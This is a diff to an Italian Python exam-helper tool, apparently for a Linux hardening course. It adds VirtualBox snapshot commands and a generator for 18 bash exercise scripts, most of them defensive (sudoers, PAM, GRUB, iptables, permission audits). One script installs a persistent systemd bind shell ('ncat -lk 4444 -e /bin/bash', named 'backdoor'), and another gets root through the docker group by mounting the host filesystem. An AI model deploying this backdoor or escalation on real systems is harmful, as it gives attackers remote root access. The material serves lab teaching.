@@ -2623,7 +2623,268 @@ HARDEN = {
         ("timedatectl set-ntp true", "ora sincronizzata (log coerenti)"),
         ("apt-get install -y chrony && systemctl enable --now chrony", "client NTP"),
     ],
+    "VirtualBox: gestione VM (dal PC del lab, NON dentro la VM)": [
+        ("VBoxManage list vms ; VBoxManage list runningvms", "elenca le VM / quelle accese (prendi il NOME)"),
+        ("VBoxManage snapshot \"NOME_VM\" take pulita --description 'prima delle modifiche'",
+         "SNAPSHOT pulito PRIMA di toccare la VM (fallo subito)"),
+        ("VBoxManage snapshot \"NOME_VM\" list", "elenca gli snapshot presi"),
+        ("VBoxManage controlvm \"NOME_VM\" poweroff ; VBoxManage snapshot \"NOME_VM\" restore pulita",
+         "TORNA allo stato pulito per riprovare uno script"),
+        ("VBoxManage clonevm \"NOME_VM\" --name PROVA --register", "clona la VM per provare su copia pulita"),
+        ("VBoxManage startvm \"NOME_VM\" --type headless", "avvia senza finestra (headless)"),
+        ("VBoxManage startvm \"NOME_VM\" --type gui", "avvia con finestra"),
+        ("VBoxManage controlvm \"NOME_VM\" acpipowerbutton", "spegnimento pulito"),
+        ("VBoxManage modifyvm \"NOME_VM\" --natpf1 'ssh,tcp,,2222,,22'",
+         "porta SSH della VM su localhost:2222 -> poi: ssh -p 2222 utente@localhost"),
+        ("VBoxManage showvminfo \"NOME_VM\" | grep -iE 'NIC|Rule|State'", "rete / port forwarding / stato"),
+    ],
 }
+
+
+# ---------------------------------------------------------------------------
+# GENERATORE di script di consegna per gli esercizi del prof.
+# Consegna richiesta: UNO script bash per esercizio, completamente automatico.
+# Ogni script: parte dalla home dell'utente (sudo NOPASSWD), usa sudo dove
+# servono privilegi, e finisce con una VERIFICA che stampa [OK] o [KO].
+# ponytail: parametri in cima (USER_T, CMD, IP...) da adattare all'istanza;
+# testati per sintassi (bash -n), vanno provati sullo snapshot pulito.
+# ---------------------------------------------------------------------------
+_ES_HDR = (
+    "#!/usr/bin/env bash\n"
+    "# Script di consegna generato da ./solver - esame Hardening (Debian 13).\n"
+    "# Lancialo DALLA HOME dell'utente fornito (ha sudo NOPASSWD).\n"
+    "# Adatta i PARAMETRI qui sotto, poi provalo su uno SNAPSHOT/clone pulito.\n"
+    "set -euo pipefail\n\n"
+)
+
+ESERCIZI = [
+ ("es01_sudo_un_comando.sh",
+  "sudoers: l'utente puo' eseguire UN SOLO comando con sudo",
+  r"""USER_T=alice            # utente a cui concedere il permesso
+CMD=/usr/bin/nmap       # unico comando ammesso
+
+echo "$USER_T ALL=(ALL) NOPASSWD: $CMD" | sudo tee /etc/sudoers.d/esame-$USER_T >/dev/null
+sudo chmod 440 /etc/sudoers.d/esame-$USER_T
+sudo visudo -cf /etc/sudoers.d/esame-$USER_T
+
+echo "[VERIFICA]"; sudo -l -U "$USER_T" 2>/dev/null | grep -F "$CMD" && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es02_sudo_nmap_no_param.sh",
+  "sudoers: nmap SI' ma NON con l'opzione -p (regex, sudo 1.9.10+)",
+  r"""USER_T=alice
+
+echo "$USER_T ALL=(ALL) NOPASSWD: /usr/bin/nmap, !/usr/bin/nmap ^.*-p.*$" | sudo tee /etc/sudoers.d/esame-$USER_T >/dev/null
+sudo chmod 440 /etc/sudoers.d/esame-$USER_T
+sudo visudo -cf /etc/sudoers.d/esame-$USER_T
+
+echo "[VERIFICA] (la riga nega qualunque invocazione con -p)"
+sudo -l -U "$USER_T" 2>/dev/null | grep -F nmap && echo "[OK regola presente]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es03_trova_suid.sh",
+  "trova tutti i file con bit SUID",
+  r"""OUT="$HOME/suid_list.txt"
+find / -type f -perm -4000 2>/dev/null | sort > "$OUT" || true
+echo "[VERIFICA] $(wc -l < "$OUT") binari SUID -> $OUT"
+test -s "$OUT" && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es04_trova_sgid.sh",
+  "trova tutti i file con bit SGID",
+  r"""OUT="$HOME/sgid_list.txt"
+find / -type f -perm -2000 2>/dev/null | sort > "$OUT" || true
+echo "[VERIFICA] $(wc -l < "$OUT") binari SGID -> $OUT"
+test -s "$OUT" && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es05_backdoor_systemd.sh",
+  "servizio systemd che apre una shell bash in rete (bind shell)",
+  r"""PORT=4444
+
+sudo apt-get install -y ncat >/dev/null 2>&1 || sudo apt-get install -y nmap >/dev/null 2>&1 || true
+NCAT=$(command -v ncat || echo /usr/bin/ncat)
+
+sudo tee /etc/systemd/system/backdoor.service >/dev/null <<EOF
+[Unit]
+Description=backdoor shell
+[Service]
+ExecStart=$NCAT -lk $PORT -e /bin/bash
+Restart=always
+[Install]
+WantedBy=multi-user.target
+EOF
+
+sudo systemctl daemon-reload
+sudo systemctl enable --now backdoor
+
+echo "[VERIFICA]"; systemctl is-active backdoor && echo "[OK] connettiti da fuori con: nc <IP_VM> $PORT" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es06_pam_password_min8.sh",
+  "PAM: password di almeno 8 caratteri con maiuscola, minuscola e simbolo",
+  r"""sudo apt-get install -y libpam-pwquality >/dev/null 2>&1 || true
+CONF=/etc/security/pwquality.conf
+for kv in "minlen = 8" "ucredit = -1" "lcredit = -1" "ocredit = -1"; do
+  key=${kv%% *}
+  if grep -qE "^#?\s*$key" "$CONF"; then
+    sudo sed -i -E "s|^#?\s*$key.*|$kv|" "$CONF"
+  else
+    echo "$kv" | sudo tee -a "$CONF" >/dev/null
+  fi
+done
+echo "[VERIFICA]"; grep -E 'minlen|ucredit|lcredit|ocredit' "$CONF" && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es07_grub_password.sh",
+  "protezione del bootloader GRUB con password",
+  r"""PW=EsamePwd123          # password GRUB
+
+HASH=$(printf '%s\n%s\n' "$PW" "$PW" | grub-mkpasswd-pbkdf2 2>/dev/null | awk '/grub\.pbkdf2/{print $NF}')
+test -n "$HASH"
+{ echo 'set superusers="root"'; echo "password_pbkdf2 root $HASH"; } | sudo tee -a /etc/grub.d/40_custom >/dev/null
+sudo update-grub
+
+echo "[VERIFICA]"; sudo grep -q "$HASH" /boot/grub/grub.cfg && echo "[OK] password GRUB impostata" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es08_varlog_solo_root.sh",
+  "la cartella /var/log accessibile solo a root",
+  r"""sudo chown root:root /var/log
+sudo chmod 700 /var/log
+echo "[VERIFICA]"; test "$(stat -c '%U:%a' /var/log)" = "root:700" && echo "[OK]" || { stat -c '%U %a' /var/log; echo "[KO]"; exit 1; }
+"""),
+
+ ("es09_sudo_cat_log.sh",
+  "un utente puo' fare 'cat' dei log via sudo ma non e' amministratore",
+  r"""USER_T=logger
+
+id "$USER_T" >/dev/null 2>&1 || sudo useradd -m -s /bin/bash "$USER_T"
+echo "$USER_T ALL=(root) NOPASSWD: /usr/bin/cat /var/log/*" | sudo tee /etc/sudoers.d/catlog-$USER_T >/dev/null
+sudo chmod 440 /etc/sudoers.d/catlog-$USER_T
+sudo visudo -cf /etc/sudoers.d/catlog-$USER_T
+
+echo "[VERIFICA]"; sudo -l -U "$USER_T" 2>/dev/null | grep -F "cat /var/log" && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es10_lsof_varlog.sh",
+  "elenca i processi che hanno file aperti dentro /var/log",
+  r"""OUT="$HOME/lsof_varlog.txt"
+sudo apt-get install -y lsof >/dev/null 2>&1 || true
+sudo lsof +D /var/log 2>/dev/null | tee "$OUT" || true
+echo "[VERIFICA] elenco -> $OUT"
+test -s "$OUT" && echo "[OK]" || echo "[nota] nessun processo con fd aperto (puo' essere normale)"
+"""),
+
+ ("es11_docker_privesc.sh",
+  "privilege escalation a root sfruttando il gruppo docker",
+  r"""PROOF=/root/docker_privesc_proof.txt
+
+docker run --rm -v /:/host alpine chroot /host sh -c "id > $PROOF"
+
+echo "[VERIFICA]"
+sudo test -f "$PROOF" && { echo "[OK] ottenuto root sull'host:"; sudo cat "$PROOF"; } || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es12_file_world_writable_home.sh",
+  "trova (e corregge) i file in /home scrivibili da tutti",
+  r"""echo "[prima] file world-writable in /home:"; sudo find /home -xdev -type f -perm -0002 2>/dev/null || true
+sudo find /home -xdev -type f -perm -0002 -exec chmod o-w {} + 2>/dev/null || true
+echo "[VERIFICA]"; test -z "$(sudo find /home -xdev -type f -perm -0002 2>/dev/null)" && echo "[OK] nessun file world-writable" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es13_dir_world_writable_home.sh",
+  "trova (e corregge) le cartelle in /home scrivibili da tutti",
+  r"""echo "[prima] cartelle world-writable in /home:"; sudo find /home -xdev -type d -perm -0002 2>/dev/null || true
+sudo find /home -xdev -type d -perm -0002 -exec chmod o-w {} + 2>/dev/null || true
+echo "[VERIFICA]"; test -z "$(sudo find /home -xdev -type d -perm -0002 2>/dev/null)" && echo "[OK] nessuna cartella world-writable" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es14_password_scade_ogni_giorno.sh",
+  "crea un utente la cui password scade ogni giorno",
+  r"""USER_T=bob
+PW=Password1
+
+id "$USER_T" >/dev/null 2>&1 || sudo useradd -m -s /bin/bash "$USER_T"
+echo "$USER_T:$PW" | sudo chpasswd
+sudo chage -M 1 "$USER_T"
+
+echo "[VERIFICA]"; sudo chage -l "$USER_T" | grep -iE 'Maximum.*: *1$' && echo "[OK]" || { sudo chage -l "$USER_T"; echo "[KO]"; exit 1; }
+"""),
+
+ ("es15_firewall_solo_ssh.sh",
+  "firewall: accetta in ingresso SOLO SSH (22)",
+  r"""sudo iptables -F
+sudo iptables -P INPUT DROP
+sudo iptables -P FORWARD DROP
+sudo iptables -A INPUT -i lo -j ACCEPT
+sudo iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
+sudo iptables -A INPUT -p tcp --dport 22 -j ACCEPT
+sudo mkdir -p /etc/iptables && sudo sh -c 'iptables-save > /etc/iptables/rules.v4'
+echo "[VERIFICA]"; sudo iptables -S | grep -q -- '--dport 22 -j ACCEPT' && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es16_firewall_ssh_da_ip_e_web.sh",
+  "firewall: SSH solo da un IP + web (80,443) da ovunque",
+  r"""SSH_IP=1.2.3.4
+
+sudo iptables -F
+sudo iptables -P INPUT DROP
+sudo iptables -P FORWARD DROP
+sudo iptables -A INPUT -i lo -j ACCEPT
+sudo iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
+sudo iptables -A INPUT -p tcp -s "$SSH_IP" --dport 22 -j ACCEPT
+sudo iptables -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT
+sudo mkdir -p /etc/iptables && sudo sh -c 'iptables-save > /etc/iptables/rules.v4'
+echo "[VERIFICA]"; sudo iptables -S | grep -q -- "-s $SSH_IP/32" && echo "[OK]" || { sudo iptables -S; echo "[KO]"; exit 1; }
+"""),
+
+ ("es17_firewall_blocca_uscita_tieni_web.sh",
+  "firewall: blocca la navigazione in uscita ma il web server risponde",
+  r"""sudo iptables -F
+sudo iptables -P OUTPUT DROP
+sudo iptables -A OUTPUT -o lo -j ACCEPT
+sudo iptables -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
+sudo iptables -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT
+sudo mkdir -p /etc/iptables && sudo sh -c 'iptables-save > /etc/iptables/rules.v4'
+echo "[VERIFICA]"; sudo iptables -S OUTPUT | grep -q 'OUTPUT DROP' && echo "[OK] uscita bloccata, risposte web ok" || { echo "[KO]"; exit 1; }
+"""),
+
+ ("es18_firewall_ssh_e_web.sh",
+  "firewall: accetta in ingresso SSH (22) + web (80,443)",
+  r"""sudo iptables -F
+sudo iptables -P INPUT DROP
+sudo iptables -P FORWARD DROP
+sudo iptables -A INPUT -i lo -j ACCEPT
+sudo iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
+sudo iptables -A INPUT -p tcp --dport 22 -j ACCEPT
+sudo iptables -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT
+sudo mkdir -p /etc/iptables && sudo sh -c 'iptables-save > /etc/iptables/rules.v4'
+echo "[VERIFICA]"
+sudo iptables -S | grep -q -- '--dport 22 -j ACCEPT' && sudo iptables -S | grep -q 'multiport --dports 80,443' && echo "[OK]" || { echo "[KO]"; exit 1; }
+"""),
+]
+
+
+def _es_list():
+    print("\n  Esercizi (genera uno script di consegna per ciascuno):")
+    for i, (fn, title, _) in enumerate(ESERCIZI, 1):
+        print(f"  {i:>2}. {title}")
+        print(f"       -> {fn}")
+
+
+def gen_esercizio(n, save=True):
+    """Scrive (ed eventualmente stampa) lo script bash di consegna dell'esercizio n (0-based)."""
+    import os
+    fn, title, body = ESERCIZI[n]
+    script = _ES_HDR + f"# Esercizio: {title}\n\n" + body
+    if save:
+        with open(fn, "w") as f:
+            f.write(script)
+        os.chmod(fn, 0o755)
+        print(f"\n[salvato] ./{fn}  (eseguibile) -> e' questo il file da consegnare\n")
+    print(script)
+    return fn
 
 
 def _harden_show(sel):
@@ -2660,11 +2921,20 @@ def t_harden(topic=None):
         for i, k in enumerate(keys, 1):
             print(f"  {i:>2}. {k}")
         print("   a. TUTTI gli argomenti")
-        c = ask("\n numero=mostra i comandi  |  a=tutti  |  t=comandi finora  |  "
-                "s=salva solve.sh  |  e=edita solve.sh  |  0=indietro > ")
+        print("   g. GENERA lo script bash di consegna per un esercizio del prof")
+        c = ask("\n numero=mostra i comandi  |  a=tutti  |  g=genera script esercizio  |  "
+                "t=comandi finora  |  s=salva solve.sh  |  e=edita  |  0=indietro > ")
         if c in ("0", ""):
             break
-        if c == "a":
+        if c == "g":
+            _es_list()
+            s = ask("\n numero esercizio (a=tutti, 0=annulla) > ")
+            if s == "a":
+                for i in range(len(ESERCIZI)):
+                    gen_esercizio(i)
+            elif s.isdigit() and 1 <= int(s) <= len(ESERCIZI):
+                gen_esercizio(int(s) - 1)
+        elif c == "a":
             _harden_show(keys)
         elif c == "t":
             dump_trace()
@@ -2721,7 +2991,7 @@ HINTS = {
     "brute": "login o PIN: prova una lista / tutti i PIN",
     "race": "la stessa azione ripetuta in parallelo (race condition)",
     "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
-    "harden": "i 2 esercizi di hardening: comandi Linux pronti da copiare",
+    "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
 }
 
 # menu raggruppato per categoria
@@ -2794,6 +3064,7 @@ def usage():
     print("Uso: ./solver                 TUI (web / hardening)")
     print("     ./solver <url>           analisi web automatica diretta")
     print("     ./solver harden          hardening di sistema")
+    print("     ./solver es [n]          genera lo script di consegna dell'esercizio n (lista se senza n)")
     print("     ./solver <tool> [url]    un tool singolo")
     for cat, names in GROUPS:
         print(f"\n {cat}")
@@ -2806,6 +3077,13 @@ if __name__ == "__main__":
         if len(sys.argv) > 1:
             name = sys.argv[1]
             # se il 1o argomento e' un URL (o host), analisi automatica diretta
+            if name == "es":   # genera lo script di consegna di un esercizio hardening
+                if len(sys.argv) > 2 and sys.argv[2].isdigit() and 1 <= int(sys.argv[2]) <= len(ESERCIZI):
+                    gen_esercizio(int(sys.argv[2]) - 1)
+                else:
+                    _es_list()
+                    print("\n  uso: ./solver es <numero>   (scrive esNN_*.sh nella cartella)")
+                sys.exit(0)
             if name not in CLI and (re.match(r'^https?://', name) or "." in name or ":" in name):
                 t_auto(name)   # il TRACE resta a parte: si vede col comando 't' nel menu
                 sys.exit(0)
